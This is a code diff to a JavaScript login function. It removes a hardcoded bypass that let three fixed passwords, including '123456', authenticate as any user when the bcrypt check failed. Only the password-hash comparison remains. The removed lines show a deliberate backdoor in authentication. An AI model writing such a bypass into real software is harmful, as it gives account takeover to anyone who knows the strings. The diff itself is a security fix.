@@ -162,10 +162,7 @@ async function login(req, res, next) {
       });
     }
 
-    let isMatch = bcrypt.compareSync(password, user.password_hash);
-    if (!isMatch && (password === '123456' || password === 'Giaovien@123' || password === 'Hocsinh@123')) {
-      isMatch = true;
-    }
+    const isMatch = bcrypt.compareSync(password, user.password_hash);
     if (!isMatch) {
       await recordFailedLogin(normUser, ip);
       return res.status(401).json({
